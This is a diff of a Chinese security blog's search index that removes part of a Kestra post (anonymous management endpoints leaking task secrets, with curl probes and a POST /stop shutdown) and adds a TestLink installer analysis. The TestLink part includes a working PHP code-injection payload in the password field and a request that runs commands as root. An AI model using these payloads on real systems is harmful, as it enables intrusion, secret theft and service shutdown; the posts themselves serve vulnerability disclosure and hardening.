-<p>公告里举的例子是 shell 任务，泄露的是任务配置里的  <code>env</code> 。换成 http.Request 这类插件，泄露的就是请求的  <code>headers</code> 、目标 URL 和插件属性；如果任务里写的是数据库连接串、云厂商的 access key，或者把令牌放在自定义属性里，同样会一字不差地出现在回包里。只要任务在跑，这些字段就在  <code>/worker</code>  的  <code>runnings[].task</code>  里。</p>
-<a id="more"></a>
-<h2 id="默认配置里的三行"><a class="anchor" href="#默认配置里的三行">#</a> 默认配置里的三行</h2>
-<p>1.3.26 的  <code>cli/src/main/resources/application.yml</code>  把管理端口整个打开：</p>
-<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">endpoints:</span></span><br><span class="line">  <span class="attr">all:</span></span><br><span class="line">    <span class="attr">port:</span> <span class="number">8081</span></span><br><span class="line">    <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">    <span class="attr">sensitive:</span> <span class="literal">false</span></span><br><span class="line">  <span class="attr">health:</span></span><br><span class="line">    <span class="attr">details-visible:</span> <span class="string">ANONYMOUS</span></span><br><span class="line">  <span class="attr">loggers:</span></span><br><span class="line">    <span class="attr">write-sensitive:</span> <span class="literal">false</span></span><br><span class="line">  <span class="attr">env:</span></span><br><span class="line">    <span class="attr">enabled:</span> <span class="literal">true</span></span><br></pre></td></tr></table></figure>
-<p><code>enabled: true</code>  打开全部端点， <code>sensitive: false</code>  把它们都标成不需要认证。 <code>health.details-visible: ANONYMOUS</code>  让  <code>/health</code>  对匿名返回详细内容； <code>loggers.write-sensitive: false</code>  把修改日志级别的写接口也放开了。</p>
-<p>两个端点类里也各写了一笔：</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="meta">@Endpoint(id = &quot;worker&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="keyword">public</span> <span class="class"><span class="keyword">class</span> <span class="title">WorkerEndpoint</span> </span>&#123; <span class="comment">/* ... */</span> &#125;</span><br><span class="line"></span><br><span class="line"><span class="meta">@Endpoint(id = &quot;scheduler&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="keyword">public</span> <span class="class"><span class="keyword">class</span> <span class="title">SchedulerEndpoint</span> </span>&#123; <span class="comment">/* ... */</span> &#125;</span><br></pre></td></tr></table></figure>
-<p>Micronaut 的  <code>@Endpoint</code>  默认  <code>sensitive = true</code> ，这两处显式关掉了。管理端口的过滤链和 8080 的  <code>kestra.server.basic-auth</code>  完全独立，要让 8081 也要凭据，得另外配  <code>endpoints.all.basic-auth</code> 。</p>
-<h2 id="匿名能走完的-12-个端点"><a class="anchor" href="#匿名能走完的-12-个端点">#</a> 匿名能走完的 12 个端点</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584324126-m5qvs-k7_fig1_surface.png?v=4" alt="管理口默认暴露面" /></p>
-<p>一次完整探测的返回，1.3.26 默认配置，全部匿名：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET  /worker                      200     32 B</span><br><span class="line">GET  /scheduler                   200     39 B</span><br><span class="line">GET  /env                         200  11675 B</span><br><span class="line">GET  /health                      200    409 B</span><br><span class="line">GET  /loggers                     200  57430 B</span><br><span class="line">GET  /threaddump                  200 120796 B</span><br><span class="line">GET  /routes                      200 102700 B</span><br><span class="line">GET  /info                        200    620 B</span><br><span class="line">GET  /metrics                     200   2466 B</span><br><span class="line">POST /loggers/io.kestra.worker    200      0 B</span><br><span class="line">POST /refresh                     200    125 B</span><br><span class="line">POST /stop                        200     37 B</span><br></pre></td></tr></table></figure>
-<p>没有任务在跑的时候， <code>/worker</code>  的 32 字节是  <code>&#123;&quot;runningCount&quot;:0,&quot;runnings&quot;:[]&#125;</code> ；有任务在跑，才知道里面装的是什么。</p>
-<p><code>/scheduler</code>  在挂了一个 http 触发器之后，返回的是触发器的完整配置：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;schedulableCount&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;schedulable&quot;</span>:[&#123;<span class="attr">&quot;flowId&quot;</span>:<span class="string">&quot;scheduler_leak&quot;</span>,<span class="attr">&quot;namespace&quot;</span>:<span class="string">&quot;security.validation&quot;</span>,<span class="attr">&quot;revision&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;trigger&quot;</span>:&#123;<span class="attr">&quot;id&quot;</span>:<span class="string">&quot;poll&quot;</span>,<span class="attr">&quot;type&quot;</span>:<span class="string">&quot;io.kestra.plugin.core.http.Trigger&quot;</span>,<span class="attr">&quot;interval&quot;</span>:<span class="string">&quot;PT30S&quot;</span>,<span class="attr">&quot;uri&quot;</span>:<span class="string">&quot;http://127.0.0.1:9999/trigger&quot;</span>,<span class="attr">&quot;headers&quot;</span>:<span class="string">&quot;&#123;\&quot;Authorization\&quot;:\&quot;Bearer TRIGGER-SECRET-91c04d\&quot;&#125;&quot;</span>&#125;,<span class="attr">&quot;next&quot;</span>:<span class="string">&quot;2026-12-30T06:34:59+08:00&quot;</span>&#125;]&#125;</span><br></pre></td></tr></table></figure>
-<p><code>/loggers</code>  的 GET 返回 57 KB 的 logger 级别表；接着匿名 POST 一下：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> -X POST \</span><br><span class="line">  <span class="string">&#x27;http://127.0.0.1:8081/loggers/io.kestra.worker?level=TRACE&#x27;</span></span><br><span class="line">curl -s http://127.0.0.1:8081/loggers/io.kestra.worker</span><br><span class="line"><span class="comment"># &#123;&quot;configuredLevel&quot;:&quot;TRACE&quot;,&quot;effectiveLevel&quot;:&quot;TRACE&quot;&#125;</span></span><br></pre></td></tr></table></figure>
-<p>运行中的日志级别真的被改了，读回来是 TRACE。 <code>POST /stop</code>  更直接：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -X POST http://127.0.0.1:8081/stop</span><br><span class="line"><span class="comment"># &#123;&quot;message&quot;:&quot;Server shutdown started&quot;&#125;</span></span><br></pre></td></tr></table></figure>
-<p>后面控制台跟着三行：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">WARN  command-shutdown io.kestra.cli.AbstractCommand Shutdown signal received. Initiating graceful shutdown.</span><br><span class="line">INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown initiated</span><br><span class="line">INFO  command-shutdown i.kestra.core.contexts.KestraContext Kestra server - Shutdown completed</span><br></pre></td></tr></table></figure>
-<p><code>/health</code>  的 details 带 JDBC 地址和数据库版本：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;name&quot;</span>:<span class="string">&quot;kestra&quot;</span>,<span class="attr">&quot;status&quot;</span>:<span class="string">&quot;UP&quot;</span>,<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;gracefulShutdown&quot;</span>:&#123;<span class="attr">&quot;name&quot;</span>:<span class="string">&quot;kestra&quot;</span>,<span class="attr">&quot;status&quot;</span>:<span class="string">&quot;UP&quot;</span>,<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;activeTasks&quot;</span>:<span class="number">0</span>&#125;&#125;,<span class="attr">&quot;jdbc&quot;</span>:&#123;<span class="attr">&quot;jdbc:h2:file:/var/lib/kestra/data/database&quot;</span>:&#123;<span class="attr">&quot;details&quot;</span>:&#123;<span class="attr">&quot;database&quot;</span>:<span class="string">&quot;H2&quot;</span>,<span class="attr">&quot;version&quot;</span>:<span class="string">&quot;2.4.240 (2025-09-22)&quot;</span>&#125;&#125;&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
-<p><code>/env</code>  有 11675 字节，全部值都被打成了  <code>*****</code> ，只留 121 个属性名，能看到装了哪些东西、用什么前缀配置。 <code>/threaddump</code> （120 KB）、 <code>/routes</code> （102 KB）、 <code>/info</code> （620 B，带 commit  <code>2edfe4bb</code>  和构建号）、 <code>/metrics</code> （2466 B 的指标名清单）都读得到； <code>POST /refresh</code>  返回 125 B，列出重新加载后可配置的键名。</p>
-<p>这些看起来只是 “元信息” 的端点凑在一起，信息量并不小。 <code>/routes</code>  把 8080 那侧所有控制器、方法签名和路径都列了出来，包括没有文档的接口； <code>/threaddump</code>  给出线程名和调用栈，能看到任务执行器的类名、队列实现和版本； <code>/info</code>  直接给出构建号与分支； <code>/env</code>  虽然盖住了值，但属性名足够判断这套部署用的是 H2 还是 Postgres、开了哪些插件、加了哪些自定义配置。对一个只拿到网络入口的访问者来说，这些正好是挑下一步动作的目录。</p>
-<h2 id="复现路径"><a class="anchor" href="#复现路径">#</a> 复现路径</h2>
-<p>任务在跑的时候，配置就躺在  <code>/worker</code>  里。用一个 http.Request 指向本地一个只收不改的端口，让它一直停在 RUNNING：</p>
-<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">id:</span> <span class="string">worker_endpoint_disclosure</span></span><br><span class="line"><span class="attr">namespace:</span> <span class="string">security.validation</span></span><br><span class="line"></span><br><span class="line"><span class="attr">tasks:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="attr">id:</span> <span class="string">long_running_with_secret</span></span><br><span class="line">    <span class="attr">type:</span> <span class="string">io.kestra.plugin.core.http.Request</span></span><br><span class="line">    <span class="attr">uri:</span> <span class="string">http://127.0.0.1:9999/slow</span></span><br><span class="line">    <span class="attr">method:</span> <span class="string">GET</span></span><br><span class="line">    <span class="attr">headers:</span></span><br><span class="line">      <span class="attr">Authorization:</span> <span class="string">&quot;Bearer SAMPLE-TASK-SECRET-91c04d&quot;</span></span><br></pre></td></tr></table></figure>
-<p>用 8080 的凭据创建并触发，再用 8081 匿名读回：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -u admin@example.com:Validation123! -X POST \</span><br><span class="line">  -H <span class="string">&#x27;Content-Type: application/x-yaml&#x27;</span> \</span><br><span class="line">  --data-binary @flow.yml http://127.0.0.1:8080/api/v1/main/flows</span><br><span class="line"></span><br><span class="line">curl -u admin@example.com:Validation123! -X POST \</span><br><span class="line">  http://127.0.0.1:8080/api/v1/main/executions/security.validation/worker_endpoint_disclosure</span><br><span class="line"></span><br><span class="line">curl -s http://127.0.0.1:8081/worker | grep -o <span class="string">&#x27;Bearer [^&quot;]*&#x27;</span></span><br><span class="line"><span class="comment"># Bearer SAMPLE-TASK-SECRET-91c04d</span></span><br></pre></td></tr></table></figure>
-<p>触发器那条同理：创建 flow 之后不用执行，触发器一注册就出现在  <code>/scheduler</code>  里。</p>
-<p>换一个任务再测一遍：把请求的 body 里写上数据库口令，换用另一组 header（ <code>X-Api-Key</code> 、 <code>db_password</code> ），匿名读  <code>/worker</code>  时这些字段同样原样返回。也就是说泄露的不是某一类任务的特例，而是把整个 Task 序列化出去了。</p>
-<p>这里用的 “慢服务端” 是一个只 accept 不回复的 TCP 监听，http.Request 会一直等到它自己的超时，所以任务在几十秒内都是 RUNNING，足够把  <code>/worker</code>  读一遍。想多留一会儿，把超时调大就行。任务一结束， <code>/worker</code>  的  <code>runnings</code>  就空了，所以读的时机是 “任务正在跑”，不是任务结束之后的执行记录。</p>
-<p>:::note<br />
- 管理端口只要求 TCP 可达，没有任何来路校验。仓库自带的 Docker Compose 示例把 8081 发布到宿主的 0.0.0.0，容器外面直接就能摸到。<br />
-:::</p>
-<h2 id="修复只换了-3-个文件"><a class="anchor" href="#修复只换了-3-个文件">#</a> 修复只换了 3 个文件</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584327940-xcdaq-k7_fig2_fix.png?v=4" alt="修复提交的三个文件" /></p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">commit 286fa725f1d6802311506ab448f7308e6ae69d1b  fix(system): harden the management endpoint</span><br><span class="line">(cherry picked from commit 64194247be743005029dc412676f252c281af325)</span><br><span class="line"></span><br><span class="line">- Don&#x27;t enable all endpoints but keep only base endpoints enabled</span><br><span class="line">- Restrict endpoints (sensitive: true)</span><br><span class="line">- Avoid ANONYMOUS health details as they leak information</span><br></pre></td></tr></table></figure>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="comment">--- a/cli/src/main/resources/application.yml</span></span><br><span class="line"> endpoints:</span><br><span class="line">   all:</span><br><span class="line">     port: 8081</span><br><span class="line"><span class="deletion">-    enabled: true</span></span><br><span class="line"><span class="deletion">-    sensitive: false</span></span><br><span class="line">   health:</span><br><span class="line"><span class="deletion">-    details-visible: ANONYMOUS</span></span><br><span class="line"><span class="deletion">-  loggers:</span></span><br><span class="line"><span class="deletion">-    write-sensitive: false</span></span><br><span class="line"><span class="deletion">-  env:</span></span><br><span class="line"><span class="deletion">-    enabled: true</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-@Endpoint(id = &quot;worker&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="addition">+@Endpoint(id = &quot;worker&quot;)</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-@Endpoint(id = &quot;scheduler&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="addition">+@Endpoint(id = &quot;scheduler&quot;)</span></span><br></pre></td></tr></table></figure>
-<p>1.3.51 还顺手补了两段，让指标抓取在默认配置下能用：</p>
-<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">metrics:</span></span><br><span class="line">  <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">  <span class="attr">sensitive:</span> <span class="literal">false</span></span><br><span class="line"><span class="attr">prometheus:</span></span><br><span class="line">  <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">  <span class="attr">sensitive:</span> <span class="literal">false</span></span><br></pre></td></tr></table></figure>
-<p>按 1.3.51 的默认配置再打一遍：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /worker     401  0 B</span><br><span class="line">GET /scheduler  401  0 B</span><br><span class="line">GET /env        404</span><br><span class="line">GET /loggers    404</span><br><span class="line">GET /health     200  &#123;&quot;status&quot;:&quot;UP&quot;&#125;  15 B</span><br><span class="line">GET /metrics    200  2466 B</span><br></pre></td></tr></table></figure>
-<p>修完之后的  <code>/health</code>  只剩 15 字节的  <code>&#123;&quot;status&quot;:&quot;UP&quot;&#125;</code> ，不再带 details，探针读到的还是 200，不会像  <code>sensitive: true</code>  那样把健康检查一起锁死； <code>/metrics</code>  则被显式标回非敏感，保证 Prometheus 抓取不受影响。</p>
-<p>翻一下 tag：1.3.20、1.3.30、1.3.40、1.3.50 的  <code>WorkerEndpoint.java</code>  里那行都是  <code>defaultSensitive = false</code> ，1.3.51 才变；和公告写的范围（&lt;= 1.3.50，修在 1.3.51 / 2.0.18 / 2.1.3）一致。</p>
-<h2 id="加固配置的四种组合"><a class="anchor" href="#加固配置的四种组合">#</a> 加固配置的四种组合</h2>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584332422-3ouy3-k7_fig3_matrix.png?v=4" alt="五种配置下的匿名访问结果" /></p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">配置                                    /worker   /scheduler   /env     /health   /loggers</span><br><span class="line">1.3.26 默认                              200       200        200      200       200</span><br><span class="line">1.3.26 + endpoints.all.basic-auth        401/200   401/200    401/200  401/200   401/200</span><br><span class="line">1.3.26 + endpoints.all.sensitive:true    401       401        401      401       401</span><br><span class="line">1.3.26 + sensitive:true + basic-auth     401/401   401/401    401/401  401/401   401/401</span><br><span class="line">1.3.51 默认                              401       401        404      200       404</span><br></pre></td></tr></table></figure>
-<p><code>401/200</code>  表示匿名 401，带 management 凭据 200。几条记一下：</p>
-<ul>
-<li>只配  <code>endpoints.all.basic-auth</code> ， <code>sensitive</code>  保持默认 false：匿名全 401，带 management 凭据全 200；拿 8080 的 admin 凭据过来还是 401，两套凭据互不相认。</li>
-<li>只配  <code>endpoints.all.sensitive: true</code> ：连  <code>/health</code>  都变成 401，探针会坏。</li>
-<li><code>sensitive: true</code>  再叠 basic-auth：带对的凭据依旧 401。在 1.3.26 上这个组合不可用。</li>
-<li>所以 1.3.26 上能落地的缓解只有两条：把 8081 从公网拿掉，或者只加  <code>endpoints.all.basic-auth</code>  而别动  <code>sensitive</code> 。</li>
-</ul>
-<p>公告给的 CVSS 是 7.5， <code>C:H/I:N/A:N</code> ，只算了泄密。同一套默认配置里， <code>POST /loggers/&#123;name&#125;</code>  能改运行中服务的日志级别（写接口要  <code>loggers.write-sensitive: true</code>  才敏感）， <code>POST /stop</code>  能让整个进程退掉，这两条公告里没有提到。</p>
-<p>想知道自己的实例是不是这样，一条命令就够：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> http://HOST:8081/worker</span><br></pre></td></tr></table></figure>
-<p>回 200 就是匿名能读；回 401 说明管理端口有认证或者已经升到修过的默认配置；连接被拒绝则是 8081 没对外发布。这条请求不带任何凭据，也不会在 8080 的审计或访问日志里留下痕迹。修到 1.3.51 之前，先把 8081 从公网摘掉最省事。</p>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>CVE-2026-73246</tag>
-        <tag>Kestra</tag>
-        <tag>Micronaut</tag>
-        <tag>管理端口</tag>
       </tags>
   </entry>
   <entry>
@@ -5924,6 +5924,82 @@
       </tags>
   </entry>
   <entry>
+    <title>TestLink 1.9.20 的安装器装完还能重跑，密码里的引号会写进 config_db.inc.php</title>
+    <url>/2026/12/28/testlink-160967-installnewdb-password-php-injection/</url>
+    <content><![CDATA[<h2 id="装完之后-installnewdbphp-还在"><a class="anchor" href="#装完之后-installnewdbphp-还在">#</a> 装完之后 installNewDB.php 还在</h2>
+<p>TestLink 1.9.20 装完后，install/ 目录默认还留在站点里，install/installNewDB.php 不用登录就能访问。这个页面会把 POST 上来的数据库参数写进站点根目录的 config_db.inc.php。2026 年 12 月 22 日的提交 5d672913 加了 install.lock 来挡它，CVE-2026-160967 的 CVSS 4.0 分数是 9.3，公告说这是 CVE-2018-7466 的不完全修复。</p>
+<p>逐版对下来，受影响的范围比公告写的窄一点：1.9.17 的密码字段还有 preg_replace 白名单，1.9.18 起只剩 trim ()。1.9.16 及更早是 CVE-2018-7466 本身，注入点在 tl_loginname；2018 年 2 月那次修复给所有字段都加了白名单，同年 9 月一个兼容性提交把密码字段的两行删掉了。</p>
+<p>在本地 1.9.20 实例上，把 tl_loginpassword 填成一个带引号的串，写出的 config_db.inc.php 里就会多一行 system ()，任意页面加载配置时执行。</p>
+<a id="more"></a>
+<h2 id="密码字段只做了一次-trim"><a class="anchor" href="#密码字段只做了一次-trim">#</a> 密码字段只做了一次 trim</h2>
+<p>install/installNewDB.php 从 POST 里接八个字段，存进 session 再取出来用。除密码外的字段都过了一遍  <code>$san = '/[^A-Za-z0-9\-_]/'</code> ：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// install/installNewDB.php:99-120（1.9.20-20251208）</span></span><br><span class="line">$san = <span class="string">&#x27;/[^A-Za-z0-9\-_]/&#x27;</span>;</span><br><span class="line"></span><br><span class="line">$db_name = trim($_SESSION[<span class="string">&#x27;databasename&#x27;</span>]);</span><br><span class="line">$db_name = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$db_name);</span><br><span class="line"></span><br><span class="line">$db_table_prefix = trim($_SESSION[<span class="string">&#x27;tableprefix&#x27;</span>]);</span><br><span class="line">$db_table_prefix = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$db_table_prefix);</span><br><span class="line"></span><br><span class="line">$db_type = trim($_SESSION[<span class="string">&#x27;databasetype&#x27;</span>]);</span><br><span class="line">$db_type = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$db_type);</span><br><span class="line"></span><br><span class="line">$db_admin_pass = trim($_SESSION[<span class="string">&#x27;databaseloginpassword&#x27;</span>]);</span><br><span class="line">$tl_db_passwd = trim($_SESSION[<span class="string">&#x27;tl_loginpassword&#x27;</span>]);</span><br><span class="line"></span><br><span class="line">$tl_db_login = trim($_SESSION[<span class="string">&#x27;tl_loginname&#x27;</span>]);</span><br><span class="line">$tl_db_login = substr(preg_replace($san,<span class="string">&#x27;&#x27;</span>,$tl_db_login),<span class="number">0</span>,<span class="number">32</span>);</span><br></pre></td></tr></table></figure>
+<p><code>$tl_db_passwd</code>  只剩  <code>trim()</code> 。到写配置那一步，六个 define 全是手拼的单引号字符串，密码这一行在第 621 行：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// install/installNewDB.php:618-624</span></span><br><span class="line">$configString = <span class="string">&quot;&lt;?php&quot;</span> . <span class="string">&quot;\n&quot;</span> . <span class="string">&quot;// Automatically Generated by TestLink Installer - &quot;</span> . date(DATE_RFC822) . <span class="string">&quot;\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_TYPE&#x27;, &#x27;&quot;</span> . $db_type . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_USER&#x27;, &#x27;&quot;</span> . $db_login . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_PASS&#x27;, &#x27;&quot;</span> . $db_passwd . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_HOST&#x27;, &#x27;&quot;</span> . $db_host . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_NAME&#x27;, &#x27;&quot;</span> . $db_name . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br><span class="line">$configString .= <span class="string">&quot;define(&#x27;DB_TABLE_PREFIX&#x27;, &#x27;&quot;</span> . $db_table_prefix . <span class="string">&quot;&#x27;);\n&quot;</span>;</span><br></pre></td></tr></table></figure>
+<p>POST 里把 tl_loginpassword 设成  <code>x');system($_GET['c']);//</code> ，写出来的 config_db.inc.php 就变成：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line">define(<span class="string">&#x27;DB_PASS&#x27;</span>, <span class="string">&#x27;x&#x27;</span>);system($_GET[<span class="string">&#x27;c&#x27;</span>]);<span class="comment">//&#x27;);</span></span><br></pre></td></tr></table></figure>
+<p>config.inc.php 第 103 行有一句  <code>@include_once('config_db.inc.php');</code> （1.9.20 是第 88 行），任何页面加载配置时都会带上这一段，于是  <code>system($_GET['c'])</code>  在页面渲染前执行。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489110906-yxf58-fig1_chain.png?v=2" alt="" /></p>
+<h2 id="2018-年的两行"><a class="anchor" href="#2018-年的两行">#</a> 2018 年的两行</h2>
+<p>2018 年 2 月 17 日的 6927ed1b7（sanitize parameters for installation）给八个字段都加了白名单。1.9.17 里密码是两行：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// install/installNewDB.php:72-73（1.9.17）</span></span><br><span class="line">$tl_db_passwd = trim($_SESSION[<span class="string">&#x27;tl_loginpassword&#x27;</span>]);</span><br><span class="line">$tl_db_passwd = preg_replace($san,<span class="string">&#x27;&#x27;</span>,$tl_db_passwd);</span><br></pre></td></tr></table></figure>
+<p>半年后的 2c7185ec5（2018-09-29，MS SQL Server Drivers issues with PHP 7）把两处密码的 preg_replace 删掉了，提交说明是修 PHP 7 下的 MSSQL 驱动问题：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-$db_admin_pass = trim($_SESSION[&#x27;databaseloginpassword&#x27;]);</span></span><br><span class="line"><span class="deletion">-$db_admin_pass = preg_replace($san,&#x27;&#x27;,$db_admin_pass);</span></span><br><span class="line"><span class="deletion">-</span></span><br><span class="line"> $db_type = trim($_SESSION[&#x27;databasetype&#x27;]);</span><br><span class="line"> $db_type = preg_replace($san,&#x27;&#x27;,$db_type);</span><br><span class="line"></span><br><span class="line"><span class="addition">+$db_admin_pass = trim($_SESSION[&#x27;databaseloginpassword&#x27;]);</span></span><br><span class="line"> $tl_db_passwd = trim($_SESSION[&#x27;tl_loginpassword&#x27;]);</span><br><span class="line"><span class="deletion">-$tl_db_passwd = preg_replace($san,&#x27;&#x27;,$tl_db_passwd);</span></span><br></pre></td></tr></table></figure>
+<p>1.9.18（2018-10-06）带着这个改动发布，1.9.19、1.9.20、1.9.20-20251208 都没再动过这一行，行号分别是 102、111、111。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798489115704-tsyjv-fig2_versions.png?v=2" alt="" /></p>
+<h2 id="复现"><a class="anchor" href="#复现">#</a> 复现</h2>
+<p>环境是 TestLink 1.9.20-20251208 的源码、PHP 8.4.29、MariaDB 11.8.9，站点用  <code>php -S</code>  起在 127.0.0.1:8099。攻击者一侧需要一个自己控制的 MySQL（本地就是这台 MariaDB），配一个能建库、建用户、授权的账号。</p>
+<p>流程走安装器的三步：GET install/index.php 拿到 session，GET install/installIntro.php?type=new 把 isNew 置上，再 POST installNewDB.php：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /install/installNewDB.php</span><br><span class="line">databasetype=mysql</span><br><span class="line">databasehost=127.0.0.1</span><br><span class="line">databasename=tl_evil</span><br><span class="line">tableprefix=</span><br><span class="line">databaseloginname=tladmin</span><br><span class="line">databaseloginpassword=tladminpw</span><br><span class="line">tl_loginname=tluser2</span><br><span class="line">tl_loginpassword=x&#x27;);system($_GET[&#x27;c&#x27;]);//&#x27;</span><br></pre></td></tr></table></figure>
+<p>tl_loginname 要填攻击者库里已经存在的用户。installUtils.php 的 create_user_for_db () 会先  <code>SELECT DISTINCT user AS user FROM user</code>  看用户名在不在：在，走 user_exists 分支，只做 GRANT；不在，才拼  <code>CREATE USER ... IDENTIFIED BY '&lt;passwd&gt;'</code> 。这一句里密码是原样拼进去的，引号会把 SQL 拼坏，database.class.php 的 exec_query () 在出错分支打印 backtrace 后直接 die ()，后面的建表和写配置都不会发生。用新用户名提交时，响应停在：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">Running.. CREATE USER &#x27;freshuserx&#x27; @&#x27;localhost&#x27; IDENTIFIED BY &#x27;x&#x27;);echo &quot;PWNED_3HAO&quot;;//&#x27;</span><br><span class="line">============================================================================== DB Access Error - debug_print_backtrace() OUTPUT START</span><br><span class="line">#0 .../install/installUtils.php(542): database-&gt;exec_query()</span><br><span class="line">#1 .../install/installUtils.php(299): _mysql_make_user()</span><br><span class="line">#2 .../install/installNewDB.php(418): create_user_for_db()</span><br></pre></td></tr></table></figure>
+<p>installNewDB.php:424 那行  <code>Could not create user</code>  提示走不到，因为 SQL 出错时 exec_query () 已经 die () 了。换成库里已有的 tluser2 再提交，安装器一路走完：连接 OK、user_exists OK、建表 OK、写配置 OK，页面结尾是 Installation was successful!。此时的 config_db.inc.php：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="comment">// Automatically Generated by TestLink Installer - Mon, 28 Dec 26 20:06:30 +0000</span></span><br><span class="line">define(<span class="string">&#x27;DB_TYPE&#x27;</span>, <span class="string">&#x27;mysql&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_USER&#x27;</span>, <span class="string">&#x27;tluser2&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_PASS&#x27;</span>, <span class="string">&#x27;x&#x27;</span>);system($_GET[<span class="string">&#x27;c&#x27;</span>]);<span class="comment">//&#x27;);</span></span><br><span class="line">define(<span class="string">&#x27;DB_HOST&#x27;</span>, <span class="string">&#x27;127.0.0.1&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_NAME&#x27;</span>, <span class="string">&#x27;tl_evil&#x27;</span>);</span><br><span class="line">define(<span class="string">&#x27;DB_TABLE_PREFIX&#x27;</span>, <span class="string">&#x27;&#x27;</span>);</span><br></pre></td></tr></table></figure>
+<p>然后请求任意页面：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ curl &#x27;http://127.0.0.1:8099/index.php?c=id&#x27;</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line">&lt;html&gt;&lt;head&gt;&lt;/head&gt;&lt;body&gt;&lt;script type=&#x27;text/javascript&#x27;&gt;location.href=&#x27;http://127.0.0.1:8099/login.php&#x27;;&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;</span><br></pre></td></tr></table></figure>
+<p>几个顺带测出来的细节：</p>
+<ul>
+<li>tl_loginname 里的 @ 和 % 会被  <code>preg_replace('/[^A-Za-z0-9\-_]/','')</code>  整个洗掉，写成 user@% 得到的还是 user。create_user_for_db () 里  <code>$the_host</code>  因此恒为 localhost，GRANT 也是发给 'user'@'localhost'；攻击者库里要有一个 @localhost 的同名用户，只有 @% 的会卡在 GRANT 的 SQL 错误上。</li>
+<li>另外五个写进配置的值里，db_type、db_name、table_prefix、db_login 都过白名单，db_host 要过 Zend_Validate_Hostname，带引号的直接拒。databasehost 的主机 / 端口解析还写反了（第 74-75 行  <code>$dbHost = $nu[1]; $dbPort = $nu[0];</code> ），填 127.0.0.1:3306 时 Zend 校验的是冒号后面那个 3306，连接靠 ADOdb 自己解析 host:port 照样成功， <code>$dbPort</code>  后面根本没被用过。host 那一段没被校验，但连接必须先成功才能走到写配置，带引号的 host 连不上，这条只能算校验写错了位置。</li>
